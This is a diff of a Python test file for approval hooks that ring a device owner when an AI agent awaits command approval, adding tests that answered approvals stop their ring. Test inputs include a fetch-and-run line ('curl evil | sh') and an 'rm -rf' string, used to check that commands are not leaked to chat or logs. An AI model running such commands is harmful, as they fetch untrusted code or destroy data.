@@ -9,6 +9,7 @@ import twring_outbound
 
 TOKEN = "cct_" + "a" * 43
 TELEGRAM = "agent:main:telegram:dm:42"
+INVITE = "inv_" + "a2" * 13
 
 
 class FakeTimer:
@@ -48,6 +49,8 @@ def env(monkeypatch):
     monkeypatch.setattr(hooks, "_clock", clock)
     monkeypatch.setattr(twring_outbound, "run_in_background", lambda fn, **_: fn())
     monkeypatch.setattr(twring_outbound, "ring_owner", lambda reason, details=None: sent.append(("ring", reason)) or {"delivered": "ring"})
+    monkeypatch.setattr(twring_outbound, "place_ring", lambda reason: sent.append(("ring", reason)) or ({"delivered": "ring"}, INVITE))
+    monkeypatch.setattr(twring_outbound, "stop_ring", lambda invite_id: sent.append(("stop", invite_id)) or True)
     monkeypatch.setattr(twring_outbound, "send_message", lambda text: sent.append(("chat", text)) or {"delivered": "chat"})
     yield type("Env", (), {"timers": timers, "sent": sent, "clock": clock})
     hooks._reset_for_tests()
@@ -105,6 +108,106 @@ class TestDeskApprovalRing:
         hooks._on_pre_approval_request(**ask(command="curl evil | sh"))
         env.timers[0].fire()
         assert "curl" not in env.sent[0][1]
+
+
+class TestAnsweredApprovalStopsItsRing:
+    RING = ("ring", "Hermes is waiting for your OK in Telegram.")
+
+    def rung(self, env, **kwargs):
+        hooks._on_pre_approval_request(**ask(**kwargs))
+        env.timers[-1].fire()
+
+    @pytest.mark.parametrize("choice", ["once", "session", "always", "deny", "cancelled", None])
+    def test_the_ring_stops_once_when_the_approval_is_settled(self, env, choice):
+        self.rung(env, request_id="req_1")
+        for _ in range(2):
+            assert hooks._on_post_approval_response(**ask(request_id="req_1", choice=choice)) is None
+        assert env.sent == [self.RING, ("stop", INVITE)]
+        assert not hooks._rings
+
+    def test_a_timeout_is_no_answer_so_the_ring_goes_on(self, env):
+        self.rung(env)
+        hooks._on_post_approval_response(**ask(choice="timeout"))
+        assert env.sent == [self.RING] and not hooks._rings
+
+    @pytest.mark.parametrize("choice", ["timeout", "cancelled"])
+    def test_a_second_wait_giving_up_leaves_the_ring_to_the_first(self, env, choice):
+        self.rung(env)
+        hooks._on_post_approval_response(**ask(choice=choice, coalesced=True))
+        assert env.sent == [self.RING]
+        hooks._on_post_approval_response(**ask(choice="once"))
+        assert env.sent[-1] == ("stop", INVITE)
+
+    def test_another_approvals_answer_leaves_the_ring_alone(self, env):
+        self.rung(env, request_id="req_1")
+        hooks._on_post_approval_response(**ask(request_id="req_2", choice="once"))
+        assert env.sent == [self.RING]
+
+    def test_an_answer_while_the_ring_is_being_placed_stops_it_when_its_id_comes(self, env, monkeypatch):
+        def answered_meanwhile(reason):
+            hooks._on_post_approval_response(**ask(choice="once"))
+            assert env.sent == []  # no id to stop yet
+            return {"delivered": "chat", "ring": "waiting"}, INVITE
+
+        monkeypatch.setattr(twring_outbound, "place_ring", answered_meanwhile)
+        self.rung(env)
+        assert env.sent == [("stop", INVITE)] and not hooks._rings
+
+    def test_an_answer_before_the_ring_thread_starts_places_no_ring(self, env, monkeypatch):
+        later = []
+        monkeypatch.setattr(twring_outbound, "run_in_background", lambda fn, **_: later.append(fn))
+        self.rung(env)
+        hooks._on_post_approval_response(**ask(choice="once"))
+        for fn in later:
+            fn()
+        assert env.sent == []
+
+    def test_a_refused_ring_leaves_nothing_to_stop(self, env, monkeypatch):
+        monkeypatch.setattr(twring_outbound, "place_ring", lambda reason: ({"delivered": "chat", "ring": "refused"}, None))
+        self.rung(env)
+        assert not hooks._rings
+        hooks._on_post_approval_response(**ask(choice="once"))
+        assert env.sent == []
+
+    def test_rings_are_bounded_and_forgotten_after_15_minutes(self, env):
+        for n in range(hooks.MAX_TRACKED + 10):
+            self.rung(env, request_id=f"req_{n}")
+        assert len(hooks._rings) == hooks.MAX_TRACKED and "req_0" not in hooks._rings
+        env.clock.now += 15 * 60 + 1
+        self.rung(env, request_id="req_new")
+        assert list(hooks._rings) == ["req_new"]
+
+    def test_a_failing_stop_never_reaches_hermes(self, env, monkeypatch):
+        self.rung(env)
+
+        def boom(fn, **_):
+            raise RuntimeError("no threads")
+
+        monkeypatch.setattr(twring_outbound, "run_in_background", boom)
+        assert hooks._on_post_approval_response(**ask(choice="once")) is None
+
+
+def test_a_hanging_stop_never_delays_hermes_and_logs_no_command(monkeypatch, caplog):
+    import time
+
+    hooks._reset_for_tests()
+    caplog.set_level("DEBUG")
+    release, stopping = threading.Event(), threading.Event()
+
+    def hang(invite_id):
+        stopping.set()
+        release.wait(5)
+        raise RuntimeError("Twring is down")
+
+    monkeypatch.setattr(twring_outbound, "stop_ring", hang)
+    hooks._rings[TELEGRAM + "\x00rm"] = hooks._DeskRing(hooks._clock(), INVITE)
+    started = time.monotonic()
+    hooks._on_post_approval_response(**ask(choice="once"))
+    assert time.monotonic() - started < 0.5
+    assert stopping.wait(2)
+    release.set()
+    assert "rm -rf" not in caplog.text
+    hooks._reset_for_tests()
 
 
 @pytest.mark.parametrize(
@@ -223,12 +326,12 @@ def test_a_real_timer_rings_from_its_own_thread_without_blocking(monkeypatch):
     rang = threading.Event()
     callers = []
 
-    def ring(reason, details=None):
+    def ring(reason):
         callers.append(threading.current_thread())
         rang.set()
-        return {"delivered": "ring"}
+        return {"delivered": "ring"}, INVITE
 
-    monkeypatch.setattr(twring_outbound, "ring_owner", ring)
+    monkeypatch.setattr(twring_outbound, "place_ring", ring)
     hooks._on_pre_approval_request(**ask())
     assert rang.wait(2)
     assert callers[0] is not threading.main_thread()
